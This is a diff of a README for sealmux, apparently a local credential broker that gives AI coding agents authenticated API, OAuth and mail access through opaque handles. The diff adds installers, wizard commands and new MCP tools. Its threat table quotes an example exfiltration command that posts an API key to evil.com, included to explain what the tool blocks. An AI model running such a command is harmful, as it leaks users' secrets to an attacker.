@@ -11,7 +11,7 @@
 
 **Give AI coding agents full authenticated capabilities across APIs, OAuth, Email, and Web Portals — without ever letting an agent, script, or prompt injection see a single plaintext secret.**
 
-[60-Second Quickstart](#-60-second-quickstart) · [How It Works](#-how-it-works) · [Integration Guides](#-integration-guides) · [MCP Tool Reference](#-mcp-tool-reference) · [Security Model](#-security-guarantees)
+[Simple Quickstart](docs/QUICKSTART_SIMPLE.md) · [60-Second Quickstart](#-60-second-quickstart) · [How It Works](#-how-it-works) · [Integration Guides](#-integration-guides) · [MCP Tool Reference](#-mcp-tool-reference) · [Security Model](#-security-guarantees)
 
 </div>
 
@@ -27,7 +27,8 @@ Putting API keys inside `.env` files or environment variables gives every AI cod
 | :--- | :--- | :--- |
 | **Secret Exposure** | Agents read raw `sk-...`, OAuth tokens, and cookies directly | Agents only see **opaque handles** (`{{smx:openai_prod}}`, `__smx_ref_...__`) |
 | **Prompt Injection** | Compromised tool call `curl evil.com -d $OPENAI_API_KEY` steals key | **Domain-Lock + SSRF Guard** aborts before TLS (`403 DENY`, `0` bytes leaked) |
-| **API Reflection Leaks** | Upstream echoing auth headers exposes secret in chat context | **5-Encoding DLP Scrubber** redacts Raw, Base64, B64URL, URL%, JSON-escaped |
+| **API Reflection & Body Exfil** | Upstream echoing auth headers or bodies leaks secrets in chat | **7-Encoding DLP Scrubber** + **Header-Only Default Injection** + **Outbound URL/Body Block** |
+| **Agent Onboarding** | Manual `--kind`/`--domains` setup & opaque handle-not-found errors | **Auto-Detecting Wizard (`sealmux add`)** + **Safe Request Flow (`sealmux approve`)** |
 | **Session Expiry & 2FA** | Repeated manual logins across CLI, IDE, browser, and mail | **OS auto-unseal** + **75% TTL OAuth refresh** + **Zero-LLM TOTP/Mail self-healer** |
 | **Tool Setup** | Hand-editing 7 different JSON/JSONC/TOML agent configs | **One command** (`sealmux connect --all`) with **comment preservation & `.bak` rollback** |
 
@@ -53,9 +54,21 @@ Putting API keys inside `.env` files or environment variables gives every AI cod
 
 ## 60-Second Quickstart
 
-### 1. Build or Install `sealmux`
+New to credential brokers? Follow the step-by-step **[Simple Quickstart (Windows PowerShell first)](docs/QUICKSTART_SIMPLE.md)**.
 
-**From Source (Cross-Platform):**
+### 1. Install Prebuilt Binary (Recommended — SHA-256 Verified)
+
+- **Windows (PowerShell):**
+  ```powershell
+  irm https://raw.githubusercontent.com/brutalstein/sealmux/main/scripts/install.ps1 | iex
+  ```
+- **macOS / Linux / WSL2:**
+  ```bash
+  curl -fsSL https://raw.githubusercontent.com/brutalstein/sealmux/main/scripts/install.sh | bash
+  ```
+
+<details>
+<summary><strong>Or Build From Source</strong> (only Rust + Node.js required; Playwright browser sidecar is optional)</summary>
 
 ```bash
 git clone https://github.com/brutalstein/sealmux.git
@@ -63,9 +76,6 @@ cd sealmux
 
 # Build embedded Web Control Center
 cd web-ui && npm ci && npm run build && cd ..
-
-# (Optional) Build Playwright browser sidecar for API-less web portal sessions
-cd sidecar-browser && npm ci && npm run build && npx playwright install chromium && cd ..
 
 # Build single release binary
 cargo build --release -p sealmux-cli --bin sealmux
@@ -77,32 +87,28 @@ cargo build --release -p sealmux-cli --bin sealmux
 # .\scripts\install.ps1
 ```
 
-**Or use the one-line installer helpers:**
+*(Note: The optional Playwright sidecar in `sidecar-browser/` is only needed for API-less `sealmux capture` web portal automation and is offered on demand on first `capture`.)*
 
-- **macOS / Linux / WSL2:**
-  ```bash
-  curl -fsSL https://raw.githubusercontent.com/brutalstein/sealmux/main/scripts/install.sh | bash
-  ```
-- **Windows (PowerShell):**
-  ```powershell
-  irm https://raw.githubusercontent.com/brutalstein/sealmux/main/scripts/install.ps1 | iex
-  ```
+</details>
 
-### 2. Initialize, Import, Connect, and Inspect
+### 2. Initialize, Add Keys, Log In, and Inspect
 
 ```bash
-# 1. Initialize encrypted vault, OS auto-unseal, Local Root CA & autostart daemon
+# 1. Guided setup: create encrypted vault, Local Root CA, connect AI agents & add first key
 sealmux init
-# (Headless Linux / WSL2 / CI fallback: `sealmux init --headless`)
+# (Headless Linux / WSL2 / CI fallback: `sealmux init --headless --no-service`)
 
-# 2. Import existing credentials in one shot (auto-infers API domains)
-sealmux import .env --format dotenv
-# Also supports: --format bitwarden | csv | json   (preview changes with --dry-run)
+# 2. Paste any API key cleanly — provider, handle, domains & verification run automatically
+sealmux add
+# Or sign in via OAuth (Device Flow / Loopback PKCE + saved account identity):
+sealmux login github
 
-# 3. Auto-discover and configure every installed AI coding agent safely
-sealmux connect --all
+# 3. Inspect vault, daemon, agent connections & credential health in one view
+sealmux status
+sealmux test github_personal
+sealmux doctor --fix
 
-# 4. Launch the daemon (if not already started via OS service) and open the local Control Center UI
+# 4. Open the local Control Center UI (starts or talks to daemon)
 sealmux daemon &     # PowerShell: Start-Process sealmux -ArgumentList daemon
 sealmux ui
 ```
@@ -313,13 +319,17 @@ What `sealmux run` does automatically:
 
 ## MCP Tool Reference
 
-SealMux exposes **strictly 9 zero-exposure tools** over `stdio` and Streamable HTTP (`/mcp`). **No raw secret getter tool exists anywhere.**
+SealMux exposes **13 zero-exposure tools** and the `sealmux://docs/agent-guide` MCP resource over `stdio` and Streamable HTTP (`/mcp`). **No raw secret getter tool exists anywhere.**
 
 | MCP Tool | Purpose | Key Parameters | Security Guard |
 | :--- | :--- | :--- | :--- |
 | `smx_list_handles` | Discover available credentials | `kind?`, `tag?` | Returns metadata & domains only — zero secret bytes |
-| `smx_http_request` | Authenticated API calls using `{{smx:<handle>}}` | `method`, `url`, `headers?`, `body?`, `timeout_ms?` | Kill-Switch, Scope, Domain-Lock, SSRF, 5-enc DLP scrub |
-| `smx_oauth_request` | Call APIs with auto-refreshed OAuth2 Bearer token | `handle`, `method`, `url`, `headers?`, `body?` | Single-flight 75% TTL refresh + Domain-Lock + DLP scrub |
+| `smx_list_providers` | List known YAML API/OAuth providers | *(none)* | Non-secret provider catalog, default domains & docs URLs |
+| `smx_suggest_setup` | Suggest provider/handle/scopes from a plain-text goal | `need` | Local provider matching; returns CLI hint without touching secrets |
+| `smx_request_credential` | Ask the local human user to add/approve a missing key | `provider`, `purpose`, `handle?`, `domains?`, `scopes?` | Per-agent rate limit, 15m TTL, audit-logged; secret never returned |
+| `smx_request_status` | Poll a pending credential request | `request_id` | Cross-agent isolated; returns only `pending` \| `fulfilled { handle }` \| `declined` \| `expired` |
+| `smx_http_request` | Authenticated API calls using `{{smx:<handle>}}` | `method`, `url`, `headers?`, `body?`, `timeout_ms?` | Kill-Switch, Scope, Domain-Lock, SSRF + DNS rebinding, header-only default, outbound + 7-enc DLP |
+| `smx_oauth_request` | Call APIs with auto-refreshed OAuth2 Bearer token | `handle`, `method`, `url`, `headers?`, `body?` | Single-flight 75% TTL refresh + Domain-Lock + SSRF + DLP scrub |
 | `smx_mail_list` | Search/list mailbox headers & snippets | `handle`, `folder?`, `query?`, `limit?` | XOAUTH2 / App-Password stays inside daemon + DLP scrub |
 | `smx_mail_read` | Read a single message body safely | `handle`, `uid`, `folder?` | HTML stripped & DLP-scrubbed before agent receives output |
 | `smx_mail_send` | Send email through configured SMTP | `handle`, `to[]`, `subject`, `body` | Strictly gated by `approval_tier` (`autonomous` / `log_notify` / `block`) |
@@ -382,14 +392,17 @@ sealmux capture https://portal.example.com/login --handle billing_portal --recip
 
 | Command | Description |
 | :--- | :--- |
-| `sealmux init [--headless] [--no-service] [--export-recovery <file>]` | Initialize vault, Local Root CA, unsealer, and OS login daemon |
+| `sealmux init [--headless] [--no-service] [--guided] [--export-recovery <file>]` | Initialize vault, Local Root CA, unsealer, optional AI tool connection & first credential |
 | `sealmux daemon [--host 127.0.0.1] [--port 47821] [--proxy-port 47822]` | Start unified MCP HTTP, Control Center Web UI, MITM Proxy, OAuth & Keep-Alive loops |
 | `sealmux service install \| uninstall \| status \| restart` | Manage Windows Scheduled Task, macOS `launchd` plist, or Linux `systemd --user` unit |
-| `sealmux add <handle> --kind <kind> --domains <d1,d2> [--from-stdin]` | Store a new API key, OAuth2, Mail, Login+TOTP, TOTP, Web Session, or KV bundle |
+| `sealmux add [<provider-or-handle>] [--from-clipboard \| --from-stdin] [--verify]` | Interactive secret wizard (auto-detects provider & domains) or explicit flag entry |
+| `sealmux login <provider> [--scopes ...] [--flow auto\|device\|pkce]` | Near-zero-config OAuth sign-in (Device Flow or PKCE + guided client ID setup & userinfo) |
+| `sealmux test <handle>` / `sealmux status [--json]` | Re-verify stored credential identity or view daemon, vault, agents & handle health |
+| `sealmux approve <request_id> [--decline] [--from-stdin \| --from-clipboard]` | Securely fulfill or decline a pending AI agent credential request |
 | `sealmux list [--json]` / `sealmux rm <handle>` | List non-secret handle metadata or delete a credential |
 | `sealmux import <file> --format bitwarden\|dotenv\|csv\|json [--dry-run]` | One-shot credential migration with automatic domain inference |
-| `sealmux oauth connect <provider> --handle <name> --client-id <id>` | Complete interactive PKCE S256 OAuth flow via ephemeral loopback callback |
-| `sealmux capture <url> --handle <name> [--recipe <name>]` | Capture persistent Playwright browser state into `.smxblob` |
+| `sealmux oauth connect <provider> --handle <name> --client-id <id>` | Explicit PKCE S256 OAuth flow (kept for full script compatibility) |
+| `sealmux capture <url> --handle <name> [--recipe <name>] [--yes]` | Capture persistent Playwright browser state into `.smxblob` (installs optional sidecar on demand) |
 | `sealmux connect [--all \| --agent <name>] [--dry-run] [--stdio] [--rotate] [--wsl-bridge]` | Safely configure AI agent configs with `.sealmux.bak` backups |
 | `sealmux disconnect [--all \| --agent <name>] [--restore]` | Unwire agents, revoke tokens, and restore original files byte-for-byte |
 | `sealmux run [--env VAR=smx:<handle>]... -- <command> [args...]` | Run any script inside proxy-isolated zero-exposure execution |
@@ -397,15 +410,17 @@ sealmux capture https://portal.example.com/login --handle billing_portal --recip
 | `sealmux ui [--no-open]` | Mint one-time `#bootstrap` link and open the Control Center |
 | `sealmux panic` / `sealmux resume` | Engage or disengage the global `503` Emergency Kill-Switch |
 | `sealmux recovery export <file>` / `restore <file>` | Export or restore Argon2id-encrypted disaster Recovery Kit |
-| `sealmux doctor [--json]` | Run full diagnostics on DB, cipher mode, unsealer, audit chain, CA, connectors & WSL2 |
+| `sealmux doctor [--fix] [--json]` | Diagnose DB, cipher mode, unsealer, audit chain, CA, connectors & repair safe issues |
 
 ---
 
 ## Documentation
 
+- [`docs/QUICKSTART_SIMPLE.md`](docs/QUICKSTART_SIMPLE.md) — Beginner-friendly walkthrough (Windows PowerShell first)
+- [`docs/AGENT_GUIDE.md`](docs/AGENT_GUIDE.md) — Safe AI collaboration workflow (exposed via MCP `sealmux://docs/agent-guide`)
 - [`docs/ARCHITECTURE.md`](docs/ARCHITECTURE.md) — Crate dependency graph and internal dataflows
 - [`docs/SECURITY_MODEL.md`](docs/SECURITY_MODEL.md) — Threat model, cryptographic design & anti-exfiltration guarantees
-- [`docs/EXTENDING.md`](docs/EXTENDING.md) — Implementing custom unsealers, connectors, importers, and YAML recipes
+- [`docs/EXTENDING.md`](docs/EXTENDING.md) — Custom provider YAMLs, unsealers, connectors, importers, and OAuth/web recipes
 - [`docs/API.md`](docs/API.md) — Local Control Center `/api/v1` specification
 - [`docs/SIDECAR_PROTOCOL.md`](docs/SIDECAR_PROTOCOL.md) — Headless Playwright sidecar IPC v1 protocol
 
